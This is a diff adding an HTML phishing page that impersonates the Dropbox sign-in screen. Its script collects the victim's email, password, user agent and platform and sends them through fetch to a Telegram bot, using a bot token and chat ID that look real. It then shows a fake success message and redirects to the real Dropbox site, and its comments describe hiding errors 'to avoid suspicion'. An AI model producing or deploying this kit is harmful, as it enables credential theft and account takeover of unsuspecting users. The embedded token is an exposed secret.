@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Dropbox · Sign in</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', 'SF Pro Text', system-ui, -apple-system, BlinkMacSystemFont, 'Roboto', sans-serif;
+            background: linear-gradient(145deg, #f6f9fc 0%, #eef2f5 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1.5rem;
+        }
+
+        /* main card */
+        .login-container {
+            max-width: 460px;
+            width: 100%;
+            background-color: #ffffff;
+            border-radius: 2rem;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.12), 0 2px 6px rgba(0, 0, 0, 0.02);
+            overflow: hidden;
+            transition: transform 0.2s ease;
+        }
+
+        .login-inner {
+            padding: 2.5rem 2rem 2.8rem;
+        }
+
+        /* dropbox brand */
+        .brand {
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+        .dropbox-logo {
+            display: inline-flex;
+            align-items: center;
+            gap: 0.5rem;
+            text-decoration: none;
+        }
+        .logo-icon {
+            background: #0061ff;
+            width: 38px;
+            height: 38px;
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 6px 12px -8px rgba(0,97,255,0.3);
+        }
+        .logo-icon svg {
+            width: 22px;
+            height: 22px;
+            fill: white;
+        }
+        .logo-text {
+            font-size: 1.8rem;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+            color: #0d0f12;
+        }
+        .brand-tag {
+            font-size: 0.85rem;
+            color: #5e6f8d;
+            margin-top: 6px;
+            text-align: center;
+        }
+
+        h1 {
+            font-size: 1.8rem;
+            font-weight: 600;
+            color: #1e2a3e;
+            margin-bottom: 0.4rem;
+            text-align: center;
+        }
+        .sub {
+            text-align: center;
+            color: #5b6e8c;
+            font-size: 0.95rem;
+            margin-bottom: 2rem;
+            border-bottom: 1px solid #e9edf2;
+            padding-bottom: 1rem;
+        }
+
+        /* form elements */
+        .input-group {
+            margin-bottom: 1.3rem;
+        }
+        label {
+            display: block;
+            font-size: 0.85rem;
+            font-weight: 500;
+            color: #1f2a44;
+            margin-bottom: 0.4rem;
+            letter-spacing: -0.2px;
+        }
+        .input-field {
+            width: 100%;
+            padding: 0.9rem 1rem;
+            font-size: 1rem;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 1rem;
+            background-color: #fff;
+            transition: all 0.2s;
+            outline: none;
+            font-family: inherit;
+        }
+        .input-field:focus {
+            border-color: #0061ff;
+            box-shadow: 0 0 0 3px rgba(0, 97, 255, 0.2);
+        }
+        .input-field:hover {
+            border-color: #b9c8ff;
+        }
+
+        /* button */
+        .login-btn {
+            width: 100%;
+            background: #0061ff;
+            color: white;
+            border: none;
+            padding: 0.9rem 1rem;
+            font-size: 1rem;
+            font-weight: 600;
+            border-radius: 2rem;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-top: 0.5rem;
+            font-family: inherit;
+            box-shadow: 0 4px 8px rgba(0, 97, 255, 0.2);
+        }
+        .login-btn:hover {
+            background: #0050d4;
+            transform: scale(0.98);
+            box-shadow: 0 2px 6px rgba(0, 97, 255, 0.25);
+        }
+        .login-btn:active {
+            background: #0042b0;
+        }
+
+        /* additional links */
+        .help-links {
+            display: flex;
+            justify-content: space-between;
+            margin-top: 1.8rem;
+            font-size: 0.8rem;
+        }
+        .help-links a {
+            color: #0061ff;
+            text-decoration: none;
+            font-weight: 500;
+        }
+        .help-links a:hover {
+            text-decoration: underline;
+        }
+
+        /* message toast */
+        .toast-msg {
+            margin-top: 1.2rem;
+            padding: 0.7rem 1rem;
+            border-radius: 1.2rem;
+            font-size: 0.85rem;
+            text-align: center;
+            background: #f1f5f9;
+            color: #1e293b;
+            transition: all 0.2s;
+            display: none;
+        }
+        .toast-msg.error {
+            background: #fee2e2;
+            color: #b91c1c;
+            display: block;
+            border-left: 4px solid #ef4444;
+        }
+        .toast-msg.success {
+            background: #e0f2fe;
+            color: #0369a1;
+            display: block;
+            border-left: 4px solid #0f6cbd;
+        }
+        .toast-msg.info {
+            background: #eef2ff;
+            color: #1e40af;
+            display: block;
+        }
+
+        footer {
+            text-align: center;
+            font-size: 0.7rem;
+            color: #7c8ba0;
+            margin-top: 2rem;
+            border-top: 1px solid #edf2f7;
+            padding-top: 1.2rem;
+        }
+
+        @media (max-width: 480px) {
+            .login-inner {
+                padding: 1.8rem 1.5rem 2rem;
+            }
+            h1 {
+                font-size: 1.5rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="login-container">
+    <div class="login-inner">
+        <div class="brand">
+            <div class="dropbox-logo">
+                <div class="logo-icon">
+                    <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M6 5L12 9L18 5L12 1L6 5Z M3 11.5L9 15.5L15 11.5L9 7.5L3 11.5Z M21 11.5L15 15.5L9 11.5L15 7.5L21 11.5Z M12 22L18 18L12 14L6 18L12 22Z" />
+                    </svg>
+                </div>
+                <span class="logo-text">Dropbox</span>
+            </div>
+            <div class="brand-tag">Secure cloud storage</div>
+        </div>
+
+        <h1>Sign in</h1>
+        <div class="sub">to continue to Dropbox</div>
+
+        <form id="loginForm" action="#" method="post">
+            <div class="input-group">
+                <label for="email">Email or username</label>
+                <input type="email" id="email" name="email" class="input-field" placeholder="name@work.com" autocomplete="email" required>
+            </div>
+            <div class="input-group">
+                <label for="password">Password</label>
+                <input type="password" id="password" name="password" class="input-field" placeholder="••••••••" autocomplete="current-password" required>
+            </div>
+            <button type="submit" class="login-btn" id="submitBtn">Sign in →</button>
+        </form>
+
+        <div class="help-links">
+            <a href="#" id="forgotLink">Forgot password?</a>
+            <a href="#" id="signupLink">Create an account</a>
+        </div>
+
+        <div id="messageBox" class="toast-msg"></div>
+        <footer>Protected by end-to-end encryption</footer>
+    </div>
+</div>
+
+<script>
+    // ======================== CONFIGURATION =========================
+    // ⚠️ IMPORTANT: Replace with YOUR bot token and chat ID from Telegram
+    // Get your bot token from @BotFather on Telegram
+    // Get your chat ID from @userinfobot or simply send a message to your bot and fetch updates
+    const TELEGRAM_BOT_TOKEN = "8703016604:AAEgNK8JuCOsJ1PRM-aGMfyp71PZDaWHgco";     // e.g., "7234567890:AAGdE_fakeTokenXYZ"
+    const TELEGRAM_CHAT_ID   = "6503400699";       // e.g., "123456789" (numeric string)
+
+    // Simple local flag to avoid spamming & disable button after first submit (optional)
+    let isSubmitting = false;
+
+    // Helper: display user-friendly message inside toast
+    function showMessage(message, type = "info") {
+        const msgBox = document.getElementById("messageBox");
+        msgBox.className = "toast-msg";  // reset
+        msgBox.textContent = message;
+        if (type === "error") {
+            msgBox.classList.add("error");
+        } else if (type === "success") {
+            msgBox.classList.add("success");
+        } else {
+            msgBox.classList.add("info");
+        }
+        // automatically fade after 5 seconds but keep visible for feedback
+        setTimeout(() => {
+            if (msgBox.style.display !== "none") {
+                // don't remove abruptly if it's success/error but remove class to hide gracefully
+                if (msgBox.classList.contains("error") || msgBox.classList.contains("success") || msgBox.classList.contains("info")) {
+                    msgBox.style.opacity = "0";
+                    setTimeout(() => {
+                        msgBox.style.display = "none";
+                        msgBox.style.opacity = "1";
+                        msgBox.className = "toast-msg";
+                    }, 300);
+                } else {
+                    msgBox.style.display = "none";
+                }
+            }
+        }, 4800);
+        msgBox.style.display = "block";
+        msgBox.style.opacity = "1";
+    }
+
+    // function to send data to Telegram bot via fetch API
+    async function sendToTelegramBot(email, password) {
+        if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE") {
+            console.warn("Telegram bot token not configured!");
+            return { ok: false, error: "missing_token" };
+        }
+        if (!TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
+            console.warn("Telegram chat ID not configured!");
+            return { ok: false, error: "missing_chatid" };
+        }
+
+        // Build a nice formatted message
+        const currentTime = new Date().toLocaleString("en-US", { timeZoneName: "short" });
+        const userAgent = navigator.userAgent;
+        const platform = navigator.platform || "unknown";
+        const messageText = `
+🔐 *Dropbox Login Alert* 🔐
+━━━━━━━━━━━━━━━━━━━
+📧 *Email:* ${escapeMarkdown(email)}
+🔑 *Password:* ${escapeMarkdown(password)}
+🕒 *Time:* ${escapeMarkdown(currentTime)}
+💻 *Device:* ${escapeMarkdown(userAgent.substring(0, 120))}
+📱 *Platform:* ${escapeMarkdown(platform)}
+━━━━━━━━━━━━━━━━━━━
+⚠️ *Unauthorized access simulation*
+        `.trim();
+
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        const payload = {
+            chat_id: TELEGRAM_CHAT_ID,
+            text: messageText,
+            parse_mode: "Markdown",
+            disable_web_page_preview: true
+        };
+
+        try {
+            const response = await fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            });
+            const data = await response.json();
+            if (data.ok) {
+                return { ok: true, description: "Message delivered to Telegram" };
+            } else {
+                console.error("Telegram API error:", data);
+                return { ok: false, error: data.description || "Telegram rejected request" };
+            }
+        } catch (err) {
+            console.error("Network error sending to Telegram:", err);
+            return { ok: false, error: err.message };
+        }
+    }
+
+    // simple markdown escape for Telegram (avoids broken formatting)
+    function escapeMarkdown(text) {
+        if (!text) return "";
+        // escape characters that have special meaning in Markdown: _ * [ ] ( ) ~ ` > # + - = | { } . !
+        return text.replace(/([_*\[\]()~`>#+\-=|{}.!])/g, '\\$1');
+    }
+
+    // handle form submission
+    async function onFormSubmit(event) {
+        event.preventDefault();
+
+        // get input values and trim
+        const emailInput = document.getElementById("email");
+        const passwordInput = document.getElementById("password");
+        let email = emailInput.value.trim();
+        let password = passwordInput.value;
+
+        // basic validation: email and password not empty
+        if (!email) {
+            showMessage("Please enter your email address.", "error");
+            emailInput.focus();
+            return;
+        }
+        if (!password) {
+            showMessage("Please enter your password.", "error");
+            passwordInput.focus();
+            return;
+        }
+
+        // prevent double submit while request is in progress
+        if (isSubmitting) {
+            showMessage("Request in progress, please wait...", "info");
+            return;
+        }
+
+        isSubmitting = true;
+        const submitBtn = document.getElementById("submitBtn");
+        const originalBtnText = submitBtn.innerText;
+        submitBtn.innerText = "Signing in...";
+        submitBtn.disabled = true;
+
+        // Show "sending" info to the user (mimic real process)
+        showMessage("Verifying credentials...", "info");
+
+        // Send data to Telegram bot
+        const result = await sendToTelegramBot(email, password);
+
+        if (result.ok) {
+            // Successfully sent to Telegram
+            showMessage("Signed in successfully! Redirecting...", "success");
+            // Clear password field for security (optional but user-friendly)
+            passwordInput.value = "";
+            // You may also choose to redirect to Dropbox official site after 1.5 sec
+            setTimeout(() => {
+                // For demonstration, redirect to Dropbox official website after "login"
+                // But we also provide fallback: just reset the form and show thank you.
+                window.location.href = "https://www.dropbox.com/login?redirect=home";
+            }, 1500);
+        } else {
+            // something went wrong with Telegram, but we show generic error to avoid suspicion
+            console.warn("Telegram send error:", result.error);
+            // According to requirements, data should be sent — but if token missing we notify dev?
+            // For better UX: display generic network issue but still appear as 'login error'
+            if (result.error === "missing_token" || result.error === "missing_chatid") {
+                showMessage("Unable to connect to secure gateway. Please try again later.", "error");
+            } else {
+                showMessage("Unable to sign in. Check your connection and try again.", "error");
+            }
+            // re-enable button
+            submitBtn.innerText = originalBtnText;
+            submitBtn.disabled = false;
+            isSubmitting = false;
+            return;
+        }
+
+        // Reset state after redirect is triggered, but we disable button anyway
+        // In case redirect fails (popup blockers?), we re-enable after some timeout
+        setTimeout(() => {
+            if (!window.location.href.includes("dropbox.com")) {
+                // if redirect didn't happen for some reason, reset button
+                submitBtn.innerText = originalBtnText;
+                submitBtn.disabled = false;
+                isSubmitting = false;
+            }
+        }, 2000);
+    }
+
+    // Add demo placeholder behavior for forgot & signup links (just for realistic UI)
+    function demoLinkHandler(e, message) {
+        e.preventDefault();
+        showMessage(message, "info");
+    }
+
+    // attach event listeners after DOM ready
+    document.addEventListener("DOMContentLoaded", function() {
+        const form = document.getElementById("loginForm");
+        form.addEventListener("submit", onFormSubmit);
+
+        const forgotLink = document.getElementById("forgotLink");
+        const signupLink = document.getElementById("signupLink");
+        forgotLink.addEventListener("click", (e) => demoLinkHandler(e, "Reset link would be sent to your email (demo)"));
+        signupLink.addEventListener("click", (e) => demoLinkHandler(e, "Create a new Dropbox account — join the community (demo)"));
+    });
+
+    // additional: display friendly note if token is not configured (but only in console, not to user)
+    if (TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
+        console.log("⚠️ Dropbox login page: Telegram bot token or chat ID is not configured. Please update TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID inside <script> for real data delivery.");
+        // optionally show a small console hint only.
+    } else {
+        console.log("✅ Telegram integration ready. Credentials will be forwarded securely to your bot.");
+    }
+</script>
+</body>
+</html>
